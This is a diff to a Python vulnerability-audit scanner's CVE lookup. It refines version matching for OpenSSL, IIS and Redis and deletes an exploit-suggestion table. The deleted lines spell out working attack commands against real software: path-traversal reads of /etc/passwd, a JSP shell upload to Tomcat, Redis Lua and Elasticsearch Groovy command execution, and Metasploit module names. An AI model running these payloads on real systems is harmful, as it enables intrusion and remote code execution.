@@ -59,27 +59,23 @@ CVE_MATRIX = {
         ]
     },
     "openssl": {
+        # OpenSSL patch releases are letters, and each key covers its lettered
+        # releases (see `_LETTER_RELEASE_PRODUCTS`): Heartbleed is 1.0.1
+        # through 1.0.1f.
         "1.0.1": [
-            {"cve": "CVE-2014-0160", "severity": "CRITICAL", "description": "Heartbleed Bug - TLS heartbeat read overrun."}
+            {"cve": "CVE-2014-0160", "severity": "CRITICAL", "fixed_in": "1.0.1g", "description": "Heartbleed Bug - TLS heartbeat read overrun."}
         ],
         "1.0.2": [
-            {"cve": "CVE-2016-2107", "severity": "HIGH", "description": "AES-NI CBC MAC check padding oracle vulnerability."}
+            {"cve": "CVE-2016-2107", "severity": "HIGH", "fixed_in": "1.0.2h", "description": "AES-NI CBC MAC check padding oracle vulnerability."}
         ],
     },
+    # Keyed as the Server header names it ("Microsoft-IIS/6.0"). Only 6.0 has
+    # WebDAV CVE-2017-7269. CVE-2021-31166 is an HTTP.sys flaw in Windows 10 /
+    # Server 2004 and 20H2 only; "Microsoft-IIS/10.0" is every IIS since 2015
+    # and cannot tell those builds apart, so it is not matched from the banner.
     "microsoft-iis": {
-        "7.5": [
-            {"cve": "CVE-2017-7269", "severity": "CRITICAL", "description": "IIS 6.0/7.5 WebDAV ScStoragePathFromUrl buffer overflow (RCE)."}
-        ],
-        "10.0": [
-            {"cve": "CVE-2021-31166", "severity": "CRITICAL", "description": "HTTP Protocol Stack Remote Code Execution (wormable)."}
-        ],
-    },
-    "iis": {
         "6.0": [
-            {"cve": "CVE-2017-7269", "severity": "CRITICAL", "description": "IIS 6.0 WebDAV buffer overflow allowing remote code execution."}
-        ],
-        "7.5": [
-            {"cve": "CVE-2017-7269", "severity": "CRITICAL", "description": "IIS WebDAV ScStoragePathFromUrl buffer overflow."}
+            {"cve": "CVE-2017-7269", "severity": "CRITICAL", "description": "IIS 6.0 WebDAV ScStoragePathFromUrl buffer overflow allowing remote code execution."}
         ],
     },
     "samba": {
@@ -108,9 +104,6 @@ CVE_MATRIX = {
         "1.4": [
             {"cve": "CVE-2015-1427", "severity": "CRITICAL", "fixed_in": "1.4.3", "description": "Elasticsearch Groovy scripting engine sandbox bypass (RCE)."}
         ],
-        "6.4": [
-            {"cve": "CVE-2018-17246", "severity": "HIGH", "description": "Kibana Local File Inclusion via Timelion/Console plugins."}
-        ],
     },
     "jenkins": {
         "2.0": [
@@ -134,101 +127,13 @@ CVE_MATRIX = {
         ],
     },
     "redis": {
+        # A Debian/Ubuntu packaging flaw, not an upstream one, and Redis INFO
+        # names no distribution. So it is inferred (SUSPECTED), never asserted.
         "5.0": [
-            {"cve": "CVE-2022-0543", "severity": "CRITICAL", "description": "Redis Lua sandbox escape allowing arbitrary command execution."}
+            {"cve": "CVE-2022-0543", "severity": "CRITICAL", "inferred": True,
+             "description": "Redis Lua sandbox escape allowing arbitrary command execution. Applies only to Redis as packaged by Debian and Ubuntu, whose builds load the system Lua library; upstream Redis is not affected.",
+             "basis": "Redis does not report who packaged it, so whether this is a Debian or Ubuntu build cannot be read. The flaw exists only in those distributions' packages: the version matched, the packaging could not be established."}
         ],
-    },
-}
-
-# ── Phase 7: Auto Exploit Suggestion Database ──
-EXPLOIT_SUGGESTIONS = {
-    "CVE-2021-41773": {
-        "metasploit": "exploit/multi/http/apache_normalize_path_rce",
-        "nuclei": "http/cves/2021/CVE-2021-41773.yaml",
-        "manual": "curl -s --path-as-is 'http://TARGET/cgi-bin/.%2e/%2e%2e/%2e%2e/etc/passwd'",
-        "description": "Apache 2.4.49 path traversal — read arbitrary files or execute CGI commands.",
-        "risk": "RCE if mod_cgi is enabled; file disclosure otherwise.",
-    },
-    "CVE-2021-42013": {
-        "metasploit": "exploit/multi/http/apache_normalize_path_rce",
-        "nuclei": "http/cves/2021/CVE-2021-42013.yaml",
-        "manual": "curl -s --path-as-is 'http://TARGET/cgi-bin/%%32%65%%32%65/%%32%65%%32%65/etc/passwd'",
-        "description": "Apache 2.4.50 bypass of CVE-2021-41773 fix — RCE via double-encoded path traversal.",
-        "risk": "Remote Code Execution (RCE).",
-    },
-    "CVE-2014-0160": {
-        "metasploit": "auxiliary/scanner/ssl/openssl_heartbleed",
-        "nuclei": "ssl/CVE-2014-0160.yaml",
-        "manual": "nmap -p PORT --script ssl-heartbleed TARGET",
-        "description": "Heartbleed — read up to 64KB of server memory per request, leaking keys and credentials.",
-        "risk": "Private key extraction, session hijacking.",
-    },
-    "CVE-2017-7269": {
-        "metasploit": "exploit/windows/iis/iis_webdav_scstoragepathfromurl",
-        "manual": "nmap -p 80 --script http-iis-webdav-vuln TARGET",
-        "description": "IIS WebDAV buffer overflow — unauthenticated remote code execution.",
-        "risk": "Remote Code Execution (RCE) as SYSTEM.",
-    },
-    "CVE-2021-31166": {
-        "metasploit": "exploit/windows/http/http_sys_cve_2021_31166",
-        "manual": "curl -H 'Accept-Encoding: AAAAAAAAAAAA, *' http://TARGET/",
-        "description": "HTTP.sys wormable RCE in Windows HTTP protocol stack.",
-        "risk": "Remote Code Execution (RCE) — wormable.",
-    },
-    "CVE-2017-7494": {
-        "metasploit": "exploit/linux/samba/is_known_pipename",
-        "manual": "smbclient //TARGET/share -N -c 'put payload.so ../../payload.so'",
-        "description": "SambaCry — upload and execute shared library on writable SMB share.",
-        "risk": "Remote Code Execution (RCE) as root.",
-    },
-    "CVE-2011-2523": {
-        "metasploit": "exploit/unix/ftp/vsftpd_234_backdoor",
-        "manual": "telnet TARGET 6200  (after triggering backdoor via FTP login with ':)' suffix)",
-        "description": "vsftpd 2.3.4 backdoor — triggers command shell on port 6200.",
-        "risk": "Remote Code Execution (RCE) as root.",
-    },
-    "CVE-2015-3306": {
-        "metasploit": "exploit/unix/ftp/proftpd_modcopy_exec",
-        "manual": "nc TARGET 21 → SITE CPFR /etc/passwd → SITE CPTO /var/www/html/passwd.txt",
-        "description": "ProFTPD mod_copy allows arbitrary file copy without authentication.",
-        "risk": "Arbitrary file read/write, potential RCE.",
-    },
-    "CVE-2018-15473": {
-        "metasploit": "auxiliary/scanner/ssh/ssh_enumusers",
-        "manual": "python3 ssh_user_enum.py --userlist users.txt TARGET",
-        "description": "OpenSSH username enumeration via malformed packets.",
-        "risk": "User enumeration for targeted brute-force.",
-    },
-    "CVE-2023-38408": {
-        "metasploit": None,
-        "manual": "Check if ssh-agent forwarding is enabled: ssh -A target",
-        "description": "OpenSSH ssh-agent PKCS#11 provider RCE via crafted shared library.",
-        "risk": "Remote Code Execution via agent forwarding.",
-    },
-    "CVE-2017-12617": {
-        "metasploit": "exploit/multi/http/tomcat_jsp_upload_bypass",
-        "nuclei": "http/cves/2017/CVE-2017-12617.yaml",
-        "manual": "curl -X PUT 'http://TARGET/shell.jsp/' -d '<% Runtime.getRuntime().exec(\"id\"); %>'",
-        "description": "Apache Tomcat JSP upload bypass via PUT method with trailing slash.",
-        "risk": "Remote Code Execution (RCE).",
-    },
-    "CVE-2022-0543": {
-        "metasploit": "exploit/linux/redis/redis_debian_sandbox_escape",
-        "manual": "redis-cli -h TARGET eval 'local io_l = package.loadlib(\"/usr/lib/x86_64-linux-gnu/liblua5.1.so.0\", \"luaopen_io\"); local io = io_l(); local f = io.popen(\"id\", \"r\"); local res = f:read(\"*a\"); f:close(); return res' 0",
-        "description": "Redis Lua sandbox escape on Debian/Ubuntu.",
-        "risk": "Remote Code Execution (RCE) as redis user.",
-    },
-    "CVE-2015-1427": {
-        "metasploit": "exploit/multi/elasticsearch/script_mvel_rce",
-        "manual": "curl -X POST 'http://TARGET:9200/_search?pretty' -H 'Content-Type: application/json' -d '{\"script_fields\":{\"exp\":{\"script\":\"java.lang.Runtime.getRuntime().exec(\\\"id\\\")\"}}}'",
-        "description": "Elasticsearch Groovy scripting sandbox bypass — arbitrary code execution.",
-        "risk": "Remote Code Execution (RCE).",
-    },
-    "CVE-2018-12613": {
-        "metasploit": "exploit/multi/http/phpmyadmin_lfi_rce",
-        "manual": "curl 'http://TARGET/phpmyadmin/index.php?target=db_sql.php%253f/../../../../../../etc/passwd'",
-        "description": "phpMyAdmin Local File Inclusion — read files and potentially execute code.",
-        "risk": "LFI → Remote Code Execution.",
     },
 }
 
@@ -281,7 +186,8 @@ def _merge_matrix(seed, snapshot):
             curated = {e.get("cve") for e in existing}
             seen = set()
             for entry in entries or []:
-                claim = (entry.get("cve"), entry.get("fixed_in"), bool(entry.get("exact_version")))
+                claim = (entry.get("cve"), entry.get("fixed_in"), bool(entry.get("exact_version")),
+                         entry.get("affected_from"), bool(entry.get("affected_from_excluded")))
                 if entry.get("cve") in curated or claim in seen:
                     continue
                 existing.append(entry)
@@ -445,12 +351,14 @@ def _version_tuple(value):
             # OpenSSH's portable release number: 9.3p2 follows 9.3p1, and a
             # fix shipped in 9.3p2 must not be credited to 9.3p1.
             parts.append(int(portable.group(1)))
-        # Only a pure-alphabetic tail is a release letter. Anything containing a
+        # A tail of letters is a release letter, and so is one followed by a
+        # packaging tag ("1.0.1e-fips"): dropping the letter there would put a
+        # vulnerable 1.0.1e level with 1.0.1. A tail that starts with a
         # separator ("-Debian", "+deb11u1", "~rc1") is packaging, and dropped.
-        elif rest and rest.isalpha():
+        elif rest and _RELEASE_LETTERS.match(rest):
             # a=1 .. z=26, so an absent letter (0) sorts first.
             ordinal = 0
-            for ch in rest.lower():
+            for ch in _RELEASE_LETTERS.match(rest).group(1).lower():
                 ordinal = ordinal * 27 + (ord(ch) - ord('a') + 1)
             parts.append(ordinal)
         else:
@@ -486,6 +394,32 @@ def _is_fixed(ver, fixed_in):
 #: OpenSSH's portable-release suffix: the "p1" in "8.9p1".
 _PORTABLE_SUFFIX = re.compile(r"p(\d+)")
 
+#: A release letter, optionally followed by a packaging tag: "g", "e-fips".
+_RELEASE_LETTERS = re.compile(r"([A-Za-z]+)(?:[-+~_].*)?$")
+
+#: Products that number patch releases with letters after the version
+#: ("1.0.1f"), so a key names its lettered releases too. Only these: elsewhere
+#: a letter can mark a pre-release ("2.0b"), which is not in the line.
+_LETTER_RELEASE_PRODUCTS = frozenset({"openssl"})
+
+
+def _below_affected_range(ver, entry):
+    """True when `ver` is below the first release the entry affects.
+
+    `affected_from` is the lower bound of an NVD range (`cve_feed`), inclusive
+    unless `affected_from_excluded`. Entries without it -- the seed, and
+    snapshots written before it existed -- have no lower bound, as before.
+    """
+    start = entry.get("affected_from")
+    if not start:
+        return False
+    a = _version_tuple(ver)
+    b = _version_tuple(start)
+    width = max(len(a), len(b))
+    a = a + (0,) * (width - len(a))
+    b = b + (0,) * (width - len(b))
+    return a <= b if entry.get("affected_from_excluded") else a < b
+
 
 def _base_release(ver):
     """`ver` without an OpenSSH portable suffix: "8.9p1" -> "8.9". Else unchanged.
@@ -500,7 +434,7 @@ def _base_release(ver):
     return f"{head}.{m.group(1)}" if m else ver
 
 
-def _version_match(ver, known_ver):
+def _version_match(ver, known_ver, letter_releases=False):
     """
     How `ver` matches a matrix key, or None if it does not.
 
@@ -508,6 +442,10 @@ def _version_match(ver, known_ver):
     not match "5.09" — and must never match "6.5.0", which is what the removed
     substring test did. A portable release ("8.9p1") matches as its base
     release ("8.9"); a key that itself carries the suffix still matches exactly.
+
+    With `letter_releases`, "1.0.1f" is in the "1.0.1" line. Without it the
+    key matched only a bare "1.0.1", which no real OpenSSL banner reports, so
+    Heartbleed was never found on the releases it affects.
     """
     for candidate in dict.fromkeys((ver, _base_release(ver))):
         if candidate == known_ver:
@@ -515,6 +453,9 @@ def _version_match(ver, known_ver):
     for candidate in dict.fromkeys((ver, _base_release(ver))):
         if candidate.startswith(known_ver + "."):
             return "version_prefix"
+    if (letter_releases and known_ver[-1:].isdigit() and ver.startswith(known_ver)
+            and re.fullmatch(r"[a-z]{1,2}(?:[-+~_][^.]*)?", ver[len(known_ver):], re.I)):
+        return "version_prefix"
     return None
 
 
@@ -549,12 +490,15 @@ def distro_packager(text):
 def _qualify_distro_build(cve_entry, packager, service_name, service_version):
     cve_entry["inferred"] = True
     cve_entry["possibly_backported"] = True
-    cve_entry["basis"] = (
+    backport = (
         f"The banner reports {service_name} {service_version} as packaged by {packager}. "
         f"{packager} backports security fixes without changing the upstream version, so "
         "this build may already carry the fix: the version matched, the patch level "
         "could not be read."
     )
+    # A seed entry that is already an inference keeps its own reason too.
+    prior = cve_entry.get("basis")
+    cve_entry["basis"] = f"{prior} {backport}" if prior else backport
 
 
 def _service_keys(matrix, svc):
@@ -565,10 +509,15 @@ def _service_keys(matrix, svc):
     "apache" all describe the same daemon — so a substring test on the *service*
     is kept deliberately. It only widens which version table is consulted; the
     version itself still has to match, which is where the precision has to be.
+
+    Every matching key, not only an exact one. An exact hit used to end the
+    search, so "microsoft-iis" never reached the `iis` table that held IIS 6.0
+    and the one IIS version with a seeded RCE matched nothing. A snapshot built
+    before the two were merged still carries an `iis` table.
     """
-    if svc in matrix:
-        return [svc]
-    return [known for known in matrix if known in svc]
+    keys = [svc] if svc in matrix else []
+    keys += [known for known in matrix if known != svc and known in svc]
+    return keys
 
 
 def lookup_cves(service_name, service_version, banner=None):
@@ -602,8 +551,8 @@ def lookup_cves(service_name, service_version, banner=None):
     it does not have.
 
     Returns deep copies. The previous version handed back references into the
-    module-level matrix and then wrote an "exploit" key into them, so up to 100
-    scan threads mutated shared global state and every emitted finding aliased it.
+    module-level matrix and then annotated them, so up to 100 scan threads
+    mutated shared global state and every emitted finding aliased it.
     """
     if not service_name or not service_version:
         return []
@@ -635,8 +584,9 @@ def lookup_cves(service_name, service_version, banner=None):
         # below keeps the exact match's `version_match` label when a CVE appears
         # at both.
         candidates = []
+        letters = known_svc in _LETTER_RELEASE_PRODUCTS
         for known_ver in table:
-            kind = _version_match(ver, known_ver)
+            kind = _version_match(ver, known_ver, letter_releases=letters)
             if kind is not None:
                 candidates.append((0 if kind == "exact" else 1, -len(known_ver),
                                    known_ver, kind))
@@ -662,6 +612,9 @@ def lookup_cves(service_name, service_version, banner=None):
                 # though it falls inside the keyed line.
                 if _is_fixed(ver, entry.get("fixed_in")):
                     continue
+                # Nor is one older than the range's first affected release.
+                if _below_affected_range(ver, entry):
+                    continue
                 matched.append((entry, kind))
 
     # Copy before annotating so the shared matrix is never touched.
@@ -677,21 +630,15 @@ def lookup_cves(service_name, service_version, banner=None):
         entry["version_match"] = kind
         cves.append(entry)
 
+    # No `exploit` key is attached. Findings used to carry Metasploit modules
+    # and copy-ready attack commands per CVE; this is an audit tool, and a
+    # report's reader needs the flaw and its risk, not the means to use it.
     packager = distro_packager(banner)
-    for cve_entry in cves:
-        cve_id = cve_entry.get("cve", "")
-        if cve_id in EXPLOIT_SUGGESTIONS:
-            cve_entry["exploit"] = copy.deepcopy(EXPLOIT_SUGGESTIONS[cve_id])
-        if packager:
+    if packager:
+        for cve_entry in cves:
             _qualify_distro_build(cve_entry, packager, service_name, service_version)
 
     return cves
-
-
-def lookup_exploits(cve_id):
-    """Return exploit suggestions for a given CVE ID."""
-    suggestion = EXPLOIT_SUGGESTIONS.get(cve_id)
-    return copy.deepcopy(suggestion) if suggestion else None
 
 
 # ── Advisories inferred from the operating system rather than a banner ────────
